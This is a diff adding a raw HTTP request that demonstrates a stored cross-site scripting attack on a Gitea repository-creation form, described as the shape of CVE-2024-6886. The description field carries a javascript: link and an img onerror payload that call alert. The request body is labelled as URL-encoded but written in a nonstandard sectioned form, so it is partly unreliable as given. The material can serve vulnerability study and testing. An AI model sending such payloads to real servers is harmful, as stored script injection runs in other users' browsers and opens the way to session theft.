@@ -1,0 +1,15 @@
+# A stored XSS through a repository description, the shape of
+# CVE-2024-6886 (Gitea 1.22.0).
+POST /repo/create HTTP/1.1
+Host: git.example.com
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:133.0) Gecko/20100101 Firefox/133.0
+Accept: text/html
+Content-Type: application/x-www-form-urlencoded
+X-Corpus-Form: 1
+
+--- uid
+1
+--- repo_name
+demo2
+--- description
+<a href="javascript:alert(document.domain)">click</a><img src=x onerror=alert(1)>
